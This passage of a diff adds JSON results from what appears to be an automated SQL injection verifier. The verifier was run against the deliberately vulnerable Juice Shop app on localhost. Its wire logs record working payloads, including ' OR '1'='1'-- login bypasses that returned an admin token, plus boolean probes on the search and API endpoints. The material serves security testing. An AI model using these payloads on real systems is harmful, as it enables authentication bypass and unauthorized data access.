+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-version-static": {
+      "status": "negative",
+      "block_layer": "parameterized",
+      "reason": "boolean true/false probes produced identical responses; parameter appears parameterized/cast",
+      "layer": "L2_diff",
+      "canary": "sqli_probe_88e0ed83",
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_88e0ed83\ncontrol: GET http://127.0.0.1:3000/rest/admin/application-version?id=1 -> HTTP 200, len=29\ntrue[numeric]: GET http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D1 -> HTTP 200, len=29\nfalse[numeric]: GET http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D2 -> HTTP 200, len=29\nverdict: negative (boolean true/false probes produced identical responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D1",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/admin/application-version?id=1+AND+1%3D2",
+          "request_body": "",
+          "request_headers": {
+            "X-POC-Actor": "hunter"
+          },
+          "status": 200,
+          "response_len": 29,
+          "response_snippet": "{\"version\":\"20.4.0-SNAPSHOT\"}"
+        }
+      ]
+    }
+  },
+  "juiceshop_post_fix_wire": {
+    "js-search-mutated": {
+      "vulnerable": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_like differential confirmed: true payload matched stable control, false payload changed response",
+      "canary": "sqli_probe_4ca40be2",
+      "probes": 8,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_4ca40be2\nbaseline_recovered: True (had_sql_meta=True)\ncontrol: GET http://127.0.0.1:3000/rest/products/search?q=apple -> HTTP 200, len=1617\ntrue[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271 -> HTTP 200, len=30, err=False\nfalse[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272 -> HTTP 200, len=30, err=False\ntrue[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271%27-- -> HTTP 500, len=942, err=True\nfalse[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272%27-- -> HTTP 500, len=942, err=True\ntrue[string_like]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D1+AND+%27%25%27%3D%27 -> HTTP 200, len=1617, err=False\nfalse[string_like]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D2+AND+%27%25%27%3D%27 -> HTTP 200, len=30, err=False\nverdict: confirmed (boolean string_like differential confirmed: true payload matched stable control, false payload changed response)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple",
+          "request_body": "",
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juic"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple",
+          "request_body": "",
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juic"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D1+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juic"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D2+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-search-clean": {
+      "vulnerable": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_like differential confirmed: true payload matched stable control, false payload changed response",
+      "canary": "sqli_probe_ddadf2ab",
+      "probes": 8,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_ddadf2ab\nbaseline_recovered: True (had_sql_meta=False)\ncontrol: GET http://127.0.0.1:3000/rest/products/search?q=apple -> HTTP 200, len=1617\ntrue[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271 -> HTTP 200, len=30, err=False\nfalse[string]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272 -> HTTP 200, len=30, err=False\ntrue[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271%27-- -> HTTP 500, len=942, err=True\nfalse[string_comment]: GET http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272%27-- -> HTTP 500, len=942, err=True\ntrue[string_like]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D1+AND+%27%25%27%3D%27 -> HTTP 200, len=1617, err=False\nfalse[string_like]: GET http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D2+AND+%27%25%27%3D%27 -> HTTP 200, len=30, err=False\nverdict: confirmed (boolean string_like differential confirmed: true payload matched stable control, false payload changed response)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple",
+          "request_body": "",
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juic"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple",
+          "request_body": "",
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juic"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "status": 500,
+          "response_len": 942,
+          "response_snippet": "<html>\n  <head>\n    <meta charset='utf-8'> \n    <title>Error: SQLITE_ERROR: incomplete input</title>\n    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n  padding: 80px 100px;\n  font: 13"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D1+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 1617,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":1,\"name\":\"Apple Juice (1000ml)\",\"description\":\"The all-time classic.\",\"price\":1.99,\"deluxePrice\":0.99,\"image\":\"apple_juice.jpg\",\"alternateImages\":[{\"file\":\"apple_juic"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/rest/products/search?q=apple%25%27+AND+1%3D2+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-login-mutated": {
+      "vulnerable": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "canary": "sqli_probe_c0e17111",
+      "probes": 5,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_c0e17111\nbaseline_recovered: False (had_sql_meta=True)\ncontrol: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\ntrue[string_or]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784, err=False\nfalse[string_or]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26, err=False\nalt_true[string_or]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784, err=False\nverdict: confirmed (boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response)",
+      "wire": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"sqli_ctrl_ee8c8e5d\",\"password\":\"x\"}",
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"sqli_ctrl_ee8c8e5d\",\"password\":\"x\"}",
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"sqli_ctrl_ee8c8e5d' OR '1'='1'--\",\"password\":\"x\"}",
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTA"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"sqli_ctrl_ee8c8e5d' AND '1'='2'--\",\"password\":\"x\"}",
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"sqli_ctrl_ee8c8e5d' OR '2'='2'--\",\"password\":\"x\"}",
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTA"
+        }
+      ]
+    },
+    "js-login-clean": {
+      "vulnerable": true,
+      "status": "confirmed",
+      "block_layer": "",
+      "unresolved_reason": "",
+      "reason": "boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response",
+      "canary": "sqli_probe_b15a38b4",
+      "probes": 5,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_b15a38b4\nbaseline_recovered: True (had_sql_meta=False)\ncontrol: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26\ntrue[string_or]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784, err=False\nfalse[string_or]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 401, len=26, err=False\nalt_true[string_or]: POST http://127.0.0.1:3000/rest/user/login -> HTTP 200, len=784, err=False\nverdict: confirmed (boolean string_or differential confirmed: false payload matched stable control, true tautologies returned consistent non-error response)",
+      "wire": [
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org\",\"password\":\"x\"}",
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org\",\"password\":\"x\"}",
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' OR '1'='1'--\",\"password\":\"x\"}",
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTA"
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' AND '1'='2'--\",\"password\":\"x\"}",
+          "status": 401,
+          "response_len": 26,
+          "response_snippet": "Invalid email or password."
+        },
+        {
+          "method": "POST",
+          "url": "http://127.0.0.1:3000/rest/user/login",
+          "request_body": "{\"email\":\"nosuchuser@example.org' OR '2'='2'--\",\"password\":\"x\"}",
+          "status": 200,
+          "response_len": 784,
+          "response_snippet": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTA"
+        }
+      ]
+    },
+    "js-challenges-safe-mutated": {
+      "vulnerable": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "canary": "sqli_probe_c4691902",
+      "probes": 10,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_c4691902\nbaseline_recovered: True (had_sql_meta=True)\ncontrol: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board -> HTTP 200, len=476\ntrue[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271 -> HTTP 200, len=30, err=False\nfalse[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272 -> HTTP 200, len=30, err=False\ntrue[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27-- -> HTTP 200, len=30, err=False\nfalse[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27-- -> HTTP 200, len=30, err=False\ntrue[string_like]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D1+AND+%27%25%27%3D%27 -> HTTP 200, len=30, err=False\nfalse[string_like]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D2+AND+%27%25%27%3D%27 -> HTTP 200, len=30, err=False\ntrue[string_paren]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%271 -> HTTP 200, len=30, err=False\nfalse[string_paren]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%272 -> HTTP 200, len=30, err=False\nverdict: negative (boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D1+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D2+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%271",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%272",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-challenges-safe-clean": {
+      "vulnerable": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "canary": "sqli_probe_c5016623",
+      "probes": 10,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_c5016623\nbaseline_recovered: True (had_sql_meta=False)\ncontrol: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board -> HTTP 200, len=476\ntrue[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271 -> HTTP 200, len=30, err=False\nfalse[string]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272 -> HTTP 200, len=30, err=False\ntrue[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27-- -> HTTP 200, len=30, err=False\nfalse[string_comment]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27-- -> HTTP 200, len=30, err=False\ntrue[string_like]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D1+AND+%27%25%27%3D%27 -> HTTP 200, len=30, err=False\nfalse[string_like]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D2+AND+%27%25%27%3D%27 -> HTTP 200, len=30, err=False\ntrue[string_paren]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%271 -> HTTP 200, len=30, err=False\nfalse[string_paren]: GET http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%272 -> HTTP 200, len=30, err=False\nverdict: negative (boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board",
+          "request_body": "",
+          "status": 200,
+          "response_len": 476,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"id\":75,\"key\":\"scoreBoardChallenge\",\"name\":\"Score Board\",\"category\":\"Miscellaneous\",\"tags\":\"Tutorial,Code Analysis,With Coding Challenge\",\"description\":\"Find the carefully"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%271%27--",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27+AND+%271%27%3D%272%27--",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D1+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%25%27+AND+1%3D2+AND+%27%25%27%3D%27",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%271",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Challenges/?name=Score+Board%27%29+AND+%28%271%27%3D%272",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-quantitys-safe-mutated": {
+      "vulnerable": false,
+      "status": "negative",
+      "block_layer": "parameterized",
+      "unresolved_reason": "",
+      "reason": "boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast",
+      "canary": "sqli_probe_41be8814",
+      "probes": 4,
+      "raw_evidence": "SQLi deterministic boolean differential verification\ncanary: sqli_probe_41be8814\nbaseline_recovered: True (had_sql_meta=True)\ncontrol: GET http://127.0.0.1:3000/api/Quantitys/?id=1 -> HTTP 200, len=161\ntrue[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1 -> HTTP 200, len=30, err=False\nfalse[numeric]: GET http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2 -> HTTP 200, len=30, err=False\nverdict: negative (boolean true/false probes produced identical non-error responses; parameter appears parameterized/cast)",
+      "wire": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 161,
+          "response_snippet": "{\"status\":\"success\",\"data\":[{\"ProductId\":1,\"id\":1,\"quantity\":66,\"limitPerUser\":5,\"createdAt\":\"2026-12-27T04:12:15.451Z\",\"updatedAt\":\"2026-12-27T04:12:15.451Z\"}]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D1",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:3000/api/Quantitys/?id=1+AND+1%3D2",
+          "request_body": "",
+          "status": 200,
+          "response_len": 30,
+          "response_snippet": "{\"status\":\"success\",\"data\":[]}"
+        }
+      ]
+    },
+    "js-quantitys-safe-clean": {
